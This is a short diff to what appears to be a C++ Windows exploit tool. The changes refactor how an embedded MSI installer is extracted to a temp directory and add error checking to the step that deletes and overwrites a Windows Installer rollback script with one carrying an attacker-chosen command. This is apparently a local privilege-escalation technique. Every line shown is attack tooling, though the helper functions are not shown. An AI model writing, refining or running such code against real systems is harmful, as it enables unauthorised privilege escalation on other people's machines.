@@ -31,13 +31,9 @@ static void start_installer(const std::wstring& msi_path, const std::wstring& co
 
 static std::wstring extract_installer()
 {
-	auto msi_path = std::wstring{fs::temp_directory_path()} + owl::misc::generate_uuid() + L".msi";
-	std::wcout << std::format(L"[*] Extracting installer to {}...", msi_path) << std::endl;
-	auto msi_data = owl::resource::get_resource(IDR_RCDATA1);
-	std::ofstream msi_file{msi_path, std::ios::binary};
-	msi_file.write(reinterpret_cast<const char*>(msi_data.data()), msi_data.size());
-	msi_file.close();
-	std::wcout << L"[+] Installer extracted." << std::endl;
+	std::wcout << L"[*] Extracting installer..." << std::endl;
+	auto msi_path = owl::resource::export_resource_to_temp(IDR_RCDATA1, L".msi").wstring();
+	std::wcout << std::format(L"[*] Installer extracted to {}...", msi_path) << std::endl;
 	return msi_path;
 }
 
@@ -151,6 +147,7 @@ int wmain(int argc, wchar_t* argv[])
 			auto rbs = owl::misc::build_rbs(L"Whatever", command);
 			THROW_IF_WIN32_BOOL_FALSE(DeleteFile(rbs_path->path().c_str()));
 			std::ofstream rbs_file{rbs_path->path(), std::ios::binary};
+			rbs_file.exceptions(std::fstream::failbit | std::fstream::badbit);
 			rbs_file.write(reinterpret_cast<const char*>(rbs.data()), rbs.size());
 			rbs_file.close();
 			std::wcout << std::format(L"[+] RBS file overwritten: {}...", rbs_path->path().wstring()) << std::endl;
